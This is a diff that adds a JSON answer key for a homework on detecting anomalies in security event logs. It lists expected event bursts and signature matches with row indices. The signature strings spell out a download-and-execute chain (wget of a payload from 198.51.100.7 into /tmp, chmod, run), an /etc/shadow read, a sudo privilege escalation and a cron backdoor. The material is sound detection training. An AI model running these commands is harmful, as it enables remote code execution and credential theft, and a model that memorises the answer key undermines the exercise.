@@ -1,0 +1,82 @@
+{
+  "note": "Индексы — 0-based номера строк данных в logs_events.csv (строка заголовка не считается). Файл предназначен для самопроверки решения ДЗ 3.",
+  "bursts": [
+    {
+      "event_type": "net_conn",
+      "process": "bash",
+      "count": 60,
+      "start_index": 7383,
+      "end_index": 7442,
+      "t_start": "2026-03-01T12:06:00",
+      "t_end": "2026-03-01T12:06:09",
+      "window_seconds": 10
+    },
+    {
+      "event_type": "net_conn",
+      "process": "postgres",
+      "count": 60,
+      "start_index": 26219,
+      "end_index": 26278,
+      "t_start": "2026-03-01T22:31:04",
+      "t_end": "2026-03-01T22:31:13",
+      "window_seconds": 10
+    },
+    {
+      "event_type": "login",
+      "process": "postgres",
+      "count": 60,
+      "start_index": 57488,
+      "end_index": 57547,
+      "t_start": "2026-03-02T15:52:00",
+      "t_end": "2026-03-02T15:52:09",
+      "window_seconds": 10
+    }
+  ],
+  "signatures": [
+    {
+      "name": "download-and-exec",
+      "substrings": [
+        "cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin",
+        "cmd=chmod +x /tmp/.cache.bin",
+        "cmd=/tmp/.cache.bin"
+      ],
+      "indices": [
+        34410,
+        34411,
+        34412
+      ],
+      "t_start": "2026-03-02T03:01:55",
+      "t_end": "2026-03-02T03:01:57"
+    },
+    {
+      "name": "shadow-read-privesc",
+      "substrings": [
+        "path=/etc/shadow",
+        "target=root method=sudo-misconfig",
+        "path=/etc/cron.d/backdoor"
+      ],
+      "indices": [
+        70674,
+        70675,
+        70676
+      ],
+      "t_start": "2026-03-02T23:08:31",
+      "t_end": "2026-03-02T23:08:34"
+    },
+    {
+      "name": "download-and-exec",
+      "substrings": [
+        "cmd=wget http://198.51.100.7/payload.bin -O /tmp/.cache.bin",
+        "cmd=chmod +x /tmp/.cache.bin",
+        "cmd=/tmp/.cache.bin"
+      ],
+      "indices": [
+        83809,
+        83810,
+        83811
+      ],
+      "t_start": "2026-03-03T06:26:15",
+      "t_end": "2026-03-03T06:26:17"
+    }
+  ]
+}
